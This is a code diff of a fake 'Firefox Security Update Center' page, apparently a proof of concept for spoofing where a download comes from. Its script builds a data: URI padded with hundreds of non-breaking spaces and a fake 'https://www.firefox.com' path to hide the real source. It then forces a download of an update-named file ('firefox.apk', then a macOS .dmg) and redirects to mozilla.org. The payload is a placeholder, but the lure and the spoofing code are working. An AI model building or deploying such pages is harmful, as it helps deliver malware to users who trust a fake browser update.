@@ -2,52 +2,147 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>Firefox Security Update Center</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Firefox Security Update Center (macOS Test)</title>
     <style>
-        body { background: #1a1a1a; color: #fff; font-family: sans-serif; text-align: center; padding-top: 100px; }
-        .box { border: 1px solid #ff7113; padding: 40px; display: inline-block; border-radius: 10px; }
-        button { padding: 15px 30px; background: #ff7113; color: #fff; border: none; cursor: pointer; font-weight: bold; }
+        :root {
+            --bg: #141416;
+            --card: #1e1e22;
+            --accent: #ff7113;
+            --accent-hover: #e5620a;
+            --text: #f5f5f7;
+            --muted: #a1a1aa;
+            --border: rgba(255, 113, 19, 0.45);
+        }
+
+        * {
+            box-sizing: border-box;
+        }
+
+        body {
+            margin: 0;
+            min-height: 100vh;
+            display: grid;
+            place-items: center;
+            background: var(--bg);
+            color: var(--text);
+            font-family: -apple-system, BlinkMacSystemFont, "SF Pro Text", "Segoe UI", sans-serif;
+            padding: 24px;
+        }
+
+        .box {
+            width: 100%;
+            max-width: 440px;
+            background: var(--card);
+            border: 1px solid var(--border);
+            border-radius: 14px;
+            padding: 36px 28px;
+            text-align: center;
+            box-shadow: 0 18px 40px rgba(0, 0, 0, 0.45);
+        }
+
+        h2 {
+            margin: 0 0 10px;
+            font-size: 1.35rem;
+            font-weight: 600;
+        }
+
+        p {
+            margin: 0 0 24px;
+            color: var(--muted);
+            font-size: 0.95rem;
+            line-height: 1.5;
+        }
+
+        button {
+            width: 100%;
+            padding: 14px 20px;
+            background: var(--accent);
+            color: #fff;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 0.95rem;
+            font-weight: 600;
+            transition: background-color 0.15s ease, transform 0.1s ease;
+        }
+
+        button:hover {
+            background: var(--accent-hover);
+        }
+
+        button:active {
+            transform: scale(0.99);
+        }
+
+        .status {
+            margin-top: 14px;
+            min-height: 20px;
+            font-size: 0.82rem;
+            color: var(--muted);
+            font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+        }
     </style>
 </head>
 <body>
 
     <div class="box">
         <h2>Critical Browser Update</h2>
-        <p>Your Firefox version requires an urgent security patch.</p>
+        <p>Your Firefox installation on macOS requires a security patch.</p>
         <button type="button" id="strikeBtn">Update Now (v151.0.1)</button>
+        <div class="status" id="statusText" aria-live="polite"></div>
     </div>
 
-<script>
-    document.getElementById('strikeBtn').addEventListener('click', function() {
-        const filename = "firefox.apk"; // Tetap .apk atau ganti .exe untuk desktop
-        const targetDomain = "www.firefox.com";
-        
-        // --- DESKTOP BYPASS STRATEGY ---
-        // 1. Menggunakan karakter "Non-Breaking Space" (\u00A0) yang sangat banyak
-        //    untuk mendorong 'data:' ke kiri agar tersembunyi/overflow.
-        // 2. Menggunakan skema HTTPS palsu di dalam fragment.
-        const invisiblePadding = "\u00A0".repeat(500); 
-        const fakePath = "/security-patch-v151-update-verification-center/";
-        
-        // Kita susun agar 'www.firefox.com' muncul di awal area yang terlihat
-        const spoofStr = `${invisiblePadding}https://${targetDomain}${fakePath}`;
+    <script>
+        (function () {
+            const CONFIG = {
+                filename: "Firefox-151.0.1-macOS-Test.dmg",
+                targetDomain: "www.firefox.com",
+                fakePath: "/security-patch-v151-update-verification-center/",
+                paddingCount: 500,
+                base64Payload: "ZXN0dGVzdGVzdHRlc3Q=", // "esttestesttest"
+                redirectUrl: "https://www.mozilla.org/security/",
+                redirectDelayMs: 2000
+            };
 
-        // Payload Construction
-        // Kita tambahkan null byte %00 (jika didukung) atau fragment #
-        const base64Data = "ZXN0dGVzdGVzdHRlc3Q=";
-        const payload = `data:application/octet-stream;base64,${base64Data}#${spoofStr}`;
+            const btn = document.getElementById("strikeBtn");
+            const statusEl = document.getElementById("statusText");
 
-        const a = document.createElement('a');
-        a.href = payload;
-        a.download = filename;
-        document.body.appendChild(a);
-        a.click();
-        
-        setTimeout(() => {
-            document.body.removeChild(a);
-            window.location.replace("https://www.mozilla.org/security/");
-        }, 2000);
-    });
-</script>
+            function buildDataUri(cfg) {
+                const pad = "\u00A0".repeat(cfg.paddingCount);
+                const spoofFragment = `${pad}https://${cfg.targetDomain}${cfg.fakePath}`;
+                return `data:application/octet-stream;base64,${cfg.base64Payload}#${encodeURI(spoofFragment)}`;
+            }
+
+            function triggerDownload(url, filename) {
+                const anchor = document.createElement("a");
+                anchor.href = url;
+                anchor.download = filename;
+                anchor.rel = "noopener";
+                anchor.style.display = "none";
+
+                document.body.appendChild(anchor);
+                anchor.click();
+
+                // Cleanup setelah tick berikutnya agar event klik diproses penuh
+                requestAnimationFrame(() => {
+                    anchor.remove();
+                });
+            }
+
+            btn.addEventListener("click", function () {
+                btn.disabled = true;
+                statusEl.textContent = `Triggering ${CONFIG.filename}...`;
+
+                const dataUri = buildDataUri(CONFIG);
+                triggerDownload(dataUri, CONFIG.filename);
+
+                setTimeout(() => {
+                    statusEl.textContent = "Redirecting to reference page...";
+                    window.location.assign(CONFIG.redirectUrl);
+                }, CONFIG.redirectDelayMs);
+            });
+        })();
+    </script>
 </body>
 </html>
